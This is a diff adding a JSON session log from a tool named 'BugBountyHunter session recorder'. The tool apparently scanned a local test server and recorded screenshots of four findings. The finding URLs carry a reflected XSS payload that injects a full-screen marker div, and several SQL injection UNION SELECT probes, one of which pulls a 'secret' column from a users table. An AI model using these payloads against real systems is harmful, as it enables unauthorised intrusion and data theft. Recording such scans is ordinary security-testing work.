@@ -1,0 +1,74 @@
+{
+  "target": "http://127.0.0.1:8138",
+  "started": "2026-09-12 16:42:14",
+  "finished": "2026-09-12 16:42:20",
+  "tool": "BugBountyHunter session recorder",
+  "browser": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+  "ffmpeg": "C:\\Program Files (x86)\\ImageMagick-7.0.10-Q8\\ffmpeg.exe",
+  "clip": "",
+  "captures": [
+    {
+      "index": 1,
+      "kind": "page",
+      "label": "http://127.0.0.1:8138",
+      "url": "http://127.0.0.1:8138",
+      "file": "shots/001_page_http_127.0.0.1_8138.png",
+      "frame": "E:\\Projects\\BugBountyHunter\\sessions\\run_20260912_164214\\frames\\001.png",
+      "finding_key": "",
+      "marker": "",
+      "captured": "2026-09-12 16:42:15",
+      "bytes": 45250
+    },
+    {
+      "index": 2,
+      "kind": "finding",
+      "label": "xss_reflect_http_127.0.0.1_8138_xss",
+      "url": "http://127.0.0.1:8138/xss?name=%3Cdiv+style%3D%27position%3Afixed%3Btop%3A0%3Bleft%3A0%3Bright%3A0%3Bbottom%3A0%3Bbackground%3A%23d00%3Bcolor%3A%23fff%3Bfont%3Abold+60px+sans-serif%3Bdisplay%3Aflex%3Balign-items%3Acenter%3Bjustify-content%3Acenter%3Bz-index%3A99999%27%3EBBH-PROOF-6295%3C%2Fdiv%3E",
+      "file": "shots/002_finding_xss_reflect_http_127.0.0.1_8138_xss.png",
+      "frame": "E:\\Projects\\BugBountyHunter\\sessions\\run_20260912_164214\\frames\\002.png",
+      "finding_key": "xss_reflect",
+      "marker": "BBH-PROOF-6295",
+      "captured": "2026-09-12 16:42:16",
+      "bytes": 16076
+    },
+    {
+      "index": 3,
+      "kind": "finding",
+      "label": "sqli_error_http_127.0.0.1_8138_sqli",
+      "url": "http://127.0.0.1:8138/sqli_union?q=username%3D%27x%27%20UNION%20SELECT%201%2C2%2C3%20--&q=%27",
+      "file": "shots/003_finding_sqli_error_http_127.0.0.1_8138_sqli.png",
+      "frame": "E:\\Projects\\BugBountyHunter\\sessions\\run_20260912_164214\\frames\\003.png",
+      "finding_key": "sqli_error",
+      "marker": "",
+      "captured": "2026-09-12 16:42:18",
+      "bytes": 34946
+    },
+    {
+      "index": 4,
+      "kind": "finding",
+      "label": "sqli_error_http_127.0.0.1_8138_sqli",
+      "url": "http://127.0.0.1:8138/sqli_union?q=username%3D%27x%27%20UNION%20SELECT%201%2C2%2Csecret%20FROM%20users%20--&q=%27",
+      "file": "shots/004_finding_sqli_error_http_127.0.0.1_8138_sqli.png",
+      "frame": "E:\\Projects\\BugBountyHunter\\sessions\\run_20260912_164214\\frames\\004.png",
+      "finding_key": "sqli_error",
+      "marker": "",
+      "captured": "2026-09-12 16:42:19",
+      "bytes": 34946
+    },
+    {
+      "index": 5,
+      "kind": "finding",
+      "label": "sqli_error_http_127.0.0.1_8138_sqli",
+      "url": "http://127.0.0.1:8138/sqli_union?q=username%3D%27x%27%20UNION%20SELECT%201%2C2%2C3%2C4%20--&q=%27",
+      "file": "shots/005_finding_sqli_error_http_127.0.0.1_8138_sqli.png",
+      "frame": "E:\\Projects\\BugBountyHunter\\sessions\\run_20260912_164214\\frames\\005.png",
+      "finding_key": "sqli_error",
+      "marker": "",
+      "captured": "2026-09-12 16:42:20",
+      "bytes": 34946
+    }
+  ],
+  "note": "Every image is a render of a URL the scanner requested \u2014 no screen capture, no user data. Benign markers only.",
+  "findings": 4,
+  "stills": 4
+}
